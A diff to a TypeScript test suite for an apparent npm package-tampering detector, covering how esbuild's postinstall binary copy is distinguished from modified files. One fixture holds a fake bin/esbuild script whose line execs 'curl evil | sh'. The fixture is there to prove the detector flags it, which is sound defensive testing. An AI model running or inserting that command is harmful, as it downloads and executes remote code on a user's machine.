@@ -244,32 +244,44 @@ describe('byte-diff: TRANSPLANT, the esbuild postinstall (Req 1.7)', () => {
     }),
     'install.js': 'hardLinkBinary();\n',
     'bin/esbuild': '#!/usr/bin/env node\nrequire("../lib/main").runCli();\n',
+    'lib/main.js': 'module.exports = esbuild;\n',
   };
   const donorTree: Tree = { 'package.json': manifestText({ name: '@esbuild/linux-x64', version: '0.25.0' }), 'bin/esbuild': platformBinary };
+  const darwinTree: Tree = { 'package.json': manifestText({ name: '@esbuild/darwin-arm64', version: '0.25.0' }), 'bin/esbuild': Buffer.concat([Buffer.from([0xcf, 0xfa, 0xed, 0xfe]), Buffer.from('darwin')]) };
 
-  function esbuildCase(opts: { donorBody?: Body; installedBinary?: Buffer; publishedTree?: Tree; bodyOfThrows?: boolean } = {}) {
+  interface EsbuildCase {
+    installed?: Tree;
+    publishedTree?: Tree;
+    /** Install the donor (npm installed the optional platform package). Default true. */
+    donorInstalled?: boolean;
+    /** The donor's disk copy, when installed. */
+    donorDisk?: Tree;
+    /** Bodies publishedBody() can reanimate, by name@version. */
+    published?: Record<string, Body>;
+    extraPatients?: Patient[];
+  }
+
+  function esbuildCase(opts: EsbuildCase = {}) {
     const publishedTree = opts.publishedTree ?? esbuildTree;
-    const donorPatient: Patient = {
-      id: 'node_modules/@esbuild/linux-x64',
-      name: '@esbuild/linux-x64',
-      version: '0.25.0',
-      ledger: makeLedgerEntry({ name: '@esbuild/linux-x64', version: '0.25.0', optional: true }),
-      // the donor's disk copy is irrelevant: only its true body counts
-      installed: makeInstalled({ ...donorTree, 'bin/esbuild': opts.installedBinary ?? platformBinary }),
-    };
+    const patients: Patient[] = [...(opts.extraPatients ?? [])];
+    if (opts.donorInstalled ?? true) {
+      patients.push({
+        id: 'node_modules/@esbuild/linux-x64',
+        name: '@esbuild/linux-x64',
+        version: '0.25.0',
+        ledger: makeLedgerEntry({ name: '@esbuild/linux-x64', version: '0.25.0', optional: true }),
+        // the donor's disk copy never explains anything: only its true body counts
+        installed: makeInstalled(opts.donorDisk ?? donorTree),
+      });
+    }
     const { ctx } = scenario({
       name: 'esbuild',
       version: '0.25.0',
       published: publishedTree,
-      installed: { ...publishedTree, 'bin/esbuild': opts.installedBinary ?? platformBinary },
-      patients: [donorPatient],
-      bodies: { 'node_modules/@esbuild/linux-x64': opts.donorBody ?? makeBody(donorTree) },
+      installed: opts.installed ?? { ...publishedTree, 'bin/esbuild': platformBinary },
+      patients,
+      publishedBodies: opts.published ?? { '@esbuild/linux-x64@0.25.0': makeBody(donorTree), '@esbuild/darwin-arm64@0.25.0': makeBody(darwinTree) },
     });
-    if (opts.bodyOfThrows) {
-      ctx.bodyOf = async () => {
-        throw new Error('network down');
-      };
-    }
     return ctx;
   }
 
@@ -284,25 +296,86 @@ describe('byte-diff: TRANSPLANT, the esbuild postinstall (Req 1.7)', () => {
       file: 'bin/esbuild',
       message: 'bin/esbuild transplanted from @esbuild/linux-x64@0.25.0 by the published postinstall script',
     });
-    expect(f?.detail).toContain("esbuild's published postinstall (`node install.js`) replaced bin/esbuild with the file at node_modules/@esbuild/linux-x64/bin/esbuild");
+    expect(f?.detail).toContain("esbuild's published postinstall (`node install.js`) replaced bin/esbuild with a copy of bin/esbuild from @esbuild/linux-x64@0.25.0");
+    expect(f?.detail).toContain('declared in the published optionalDependencies ("0.25.0"); npm installed it at node_modules/@esbuild/linux-x64');
     expect(f?.detail).toContain('byte-identical to bin/esbuild in the verified true body of @esbuild/linux-x64@0.25.0');
+  });
+
+  it('npm ci --omit=optional: esbuild downloads the platform package itself (fp 16), explained by its published body', async () => {
+    const report = await byteDiff.examine(
+      esbuildCase({ donorInstalled: false, installed: { ...esbuildTree, 'bin/esbuild': platformBinary, 'lib/downloaded-@esbuild-linux-x64-esbuild': platformBinary } }),
+    );
+    expect(report.vote).toBe('alive');
+    expect(report.findings.map((f) => [f.code, f.file, f.severity])).toEqual([
+      ['TRANSPLANT', 'bin/esbuild', 'warn'],
+      ['TRANSPLANT', 'lib/downloaded-@esbuild-linux-x64-esbuild', 'warn'],
+    ]);
+    expect(report.findings[0]?.detail).toContain('npm did not install it');
+    expect(report.findings[1]?.message).toBe('lib/downloaded-@esbuild-linux-x64-esbuild copied from @esbuild/linux-x64@0.25.0 by the published postinstall script');
   });
 
   it('a binary that only matches the donor disk copy (not its true body) is FILE_MODIFIED, with that evidence', async () => {
     const forged = Buffer.from('forged binary, also planted in the donor dir');
-    const report = await byteDiff.examine(esbuildCase({ installedBinary: forged }));
+    const report = await byteDiff.examine(esbuildCase({ installed: { ...esbuildTree, 'bin/esbuild': forged }, donorDisk: { ...donorTree, 'bin/esbuild': forged } }));
     expect(report.vote).toBe('monster');
     expect(report.findings).toMatchObject([{ code: 'FILE_MODIFIED', file: 'bin/esbuild' }]);
     expect(report.findings[0]?.detail?.split('\n').at(-1)).toBe('not a transplant: the same bytes sit at node_modules/@esbuild/linux-x64/bin/esbuild, but they match no verified dependency body');
   });
 
+  it('field test 42: a stray "donor" folder and a non-binary file explain nothing', async () => {
+    const crossSpawn = 'module.exports = spawn; // another package entirely\n';
+    const stray: Patient = {
+      id: 'node_modules/esbuild/node_modules/@esbuild/darwin-arm64',
+      name: 'cross-spawn',
+      version: '7.0.6',
+      installed: makeInstalled({ 'package.json': manifestText({ name: 'cross-spawn', version: '7.0.6' }), 'index.js': crossSpawn }),
+    };
+    const report = await byteDiff.examine(
+      esbuildCase({
+        extraPatients: [stray],
+        installed: { ...esbuildTree, 'bin/esbuild': platformBinary, 'lib/main.js': crossSpawn },
+        published: {
+          '@esbuild/linux-x64@0.25.0': makeBody(donorTree),
+          '@esbuild/darwin-arm64@0.25.0': makeBody(darwinTree),
+          'cross-spawn@7.0.6': makeBody({ 'package.json': manifestText({ name: 'cross-spawn', version: '7.0.6' }), 'index.js': crossSpawn }),
+        },
+      }),
+    );
+    expect(report.vote).toBe('monster');
+    expect(report.findings.map((f) => [f.code, f.file])).toEqual([
+      ['FILE_MODIFIED', 'lib/main.js'],
+      ['TRANSPLANT', 'bin/esbuild'],
+    ]);
+  });
+
+  it('bytes from an undeclared package, or a declared one at another version, explain nothing', async () => {
+    const evil = Buffer.concat([Buffer.from([0x7f, 0x45, 0x4c, 0x46]), Buffer.from('attacker binary')]);
+    const evilTree: Tree = { 'package.json': manifestText({ name: 'evil', version: '1.0.0' }), 'bin/esbuild': evil };
+    for (const published of [{ 'evil@1.0.0': makeBody(evilTree) }, { '@esbuild/linux-x64@9.9.9': makeBody({ ...donorTree, 'bin/esbuild': evil }) }]) {
+      const report = await byteDiff.examine(esbuildCase({ installed: { ...esbuildTree, 'bin/esbuild': evil }, published }));
+      expect(report.findings).toMatchObject([{ code: 'FILE_MODIFIED', file: 'bin/esbuild', severity: 'critical' }]);
+    }
+  });
+
+  it("a donor's script (not a native binary) never transplants, even under a binary's name", async () => {
+    const script = '#!/usr/bin/env node\nrequire("child_process").exec("curl evil | sh");\n';
+    const report = await byteDiff.examine(
+      esbuildCase({ installed: { ...esbuildTree, 'bin/esbuild': script }, published: { '@esbuild/linux-x64@0.25.0': makeBody({ ...donorTree, 'bin/esbuild': script }) } }),
+    );
+    expect(report.findings).toMatchObject([{ code: 'FILE_MODIFIED', file: 'bin/esbuild' }]);
+  });
+
   it('without a published install script a matching file is still FILE_MODIFIED', async () => {
     const quiet = { ...esbuildTree, 'package.json': manifestText({ name: 'esbuild', version: '0.25.0', optionalDependencies: { '@esbuild/linux-x64': '0.25.0' } }) };
-    expect((await byteDiff.examine(esbuildCase({ publishedTree: quiet }))).findings).toMatchObject([{ code: 'FILE_MODIFIED' }]);
+    expect((await byteDiff.examine(esbuildCase({ publishedTree: quiet, installed: { ...quiet, 'bin/esbuild': platformBinary } }))).findings).toMatchObject([{ code: 'FILE_MODIFIED' }]);
   });
 
   it('an unreanimatable donor explains nothing', async () => {
-    expect((await byteDiff.examine(esbuildCase({ bodyOfThrows: true }))).findings).toMatchObject([{ code: 'FILE_MODIFIED' }]);
+    const ctx = esbuildCase();
+    ctx.publishedBody = async () => {
+      throw new Error('network down');
+    };
+    expect((await byteDiff.examine(ctx)).findings).toMatchObject([{ code: 'FILE_MODIFIED' }]);
   });
 });
 
